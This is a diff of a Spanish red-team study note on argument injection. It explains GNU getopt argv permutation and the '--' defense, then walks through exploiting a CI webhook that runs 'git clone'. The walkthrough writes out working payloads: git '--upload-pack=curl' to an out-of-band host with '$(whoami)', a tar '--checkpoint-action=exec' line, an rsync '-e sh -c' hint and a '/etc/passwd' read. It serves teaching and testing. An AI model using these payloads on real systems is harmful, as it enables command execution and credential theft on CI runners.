@@ -3,10 +3,10 @@ tags:
   - Web/Red-Team
   - Pentesting/Explotacion
   - Command-Injection
-Descripción: "Todo el módulo asume que controlas el comando o puedes encadenar el tuyo con operadores (;, |, &&)"
-Fecha de actualización: 2026-06-13
+Descripción: "El atacante no controla el comando sino uno de sus argumentos: inyectar opciones convierte un binario inocente en lectura, escritura o RCE"
+Fecha de actualización: 2026-12-11
 Nota previa: "[[10 - Arsenal de herramientas para Command Injection]]"
-Nota siguiente:
+Nota siguiente: "[[12 - Command injection en Windows]]"
 Area: "[[Command Injection.base|Command Injection]]"
 ---
 
@@ -45,6 +45,56 @@ $ tar czf archive.tar.gz --checkpoint=1 --checkpoint-action=exec=sh\ shell.sh *
 ```
 
 Si controlas un argumento del `tar`, ese `--checkpoint-action=exec` ejecuta tu comando sin un solo metacarácter de shell.
+
+# Por qué la posición del argumento casi nunca te salva
+
+La objeción intuitiva del desarrollador es "pero la entrada del usuario va **al final**, después del subcomando y de todas mis opciones, así que no puede ser una opción". Es falso, y el motivo está en la biblioteca estándar de C.
+
+<mark style="background: #ADCCFFA6;">El `getopt` de GNU **permuta** `argv`</mark>: recorre toda la lista de argumentos buscando opciones donde sea, y las reordena para dejar los operandos al final. No se detiene en el primer argumento que no empieza por `-`. Ese comportamiento solo se desactiva si el programa pone un `+` al principio de su *optstring* o si la variable de entorno `POSIXLY_CORRECT` está definida — <mark style="background: #FF5582A6;">dos cosas que casi ningún binario de uso común hace</mark>.
+
+| Posición de tu entrada | ¿Se interpreta como opción? |
+| - | - |
+| Primer argumento | Sí |
+| En medio, entre opciones y operandos | Sí |
+| **Último argumento** | <mark style="background: #FFB86CA6;">Sí, por la permutación de `getopt`</mark> |
+| Después de un `--` literal | No — es el único caso seguro |
+
+De ahí que el `--` sea la defensa y no una mera buena práctica: es lo único que apaga el escaneo de opciones.
+
+# Explotación de principio a fin: un webhook que clona repos
+
+El caso realista más común. Una aplicación de CI recibe una URL de repositorio y la clona:
+
+```python
+# El desarrollador ya evitó la command injection clásica
+url = request.json["repo_url"]
+subprocess.run(["git", "clone", url, "/tmp/build"], shell=False, check=True)
+```
+
+**Paso 1 — confirmar que tu entrada se lee como opción.** Envía `--help` como `repo_url` y mira la respuesta o los logs:
+
+```json
+{"repo_url": "--help"}
+```
+
+<mark style="background: #FF5582A6;">Si la respuesta (o el error devuelto al usuario) contiene el texto de uso de `git clone`, está confirmado</mark>: tu valor llega a `argv` como opción. Ese error de la aplicación, que normalmente es ruido, aquí es el oráculo.
+
+**Paso 2 — elegir el flag que ejecuta.** `git clone` acepta `--upload-pack`, que indica el programa a ejecutar en el otro extremo; con una ruta local, ese programa corre **en el host que clona**:
+
+```json
+{"repo_url": "--upload-pack=curl https://oast.pro/$(whoami) ;", "...": "..."}
+```
+
+**Paso 3 — confirmar fuera de banda.** Como la salida del `git` no se devuelve, el oráculo es el mismo que en la [[01 - Detección de Command Injection|detección ciega]]: una petición DNS o HTTP a tu `interactsh`. En cuanto llega la *callback*, tienes ejecución de comandos en el runner de CI.
+
+**Paso 4 — valorar el impacto antes de escalar.** Un runner de CI suele tener <mark style="background: #FFB86CA6;">credenciales de registry, tokens de despliegue y acceso a la red interna</mark>, así que el hallazgo es crítico casi por definición. Documenta la *callback* y párate ahí: seguir hacia el token es, en muchos programas, fuera de alcance.
+
+> [!example]+ El mismo patrón, otros binarios
+> - Una función de "exportar a PDF" que invoca `wkhtmltopdf <url>` → inyectar `--read-args-from-stdin` o rutas locales (`file:///etc/passwd`) para leer ficheros.
+> - Un conversor que llama a `convert <fichero>` (ImageMagick) → el prefijo de protocolo y las *delegate policies*.
+> - Un backup que ejecuta `rsync <destino>` → `-e 'sh -c ...'`.
+>
+> La pregunta siempre es la misma: <mark style="background: #8000E1A6;">¿qué opción de este binario escribe, lee o ejecuta?</mark> Y la respuesta está en su propio `--help`, no en una lista de payloads.
 
 # Detección
 
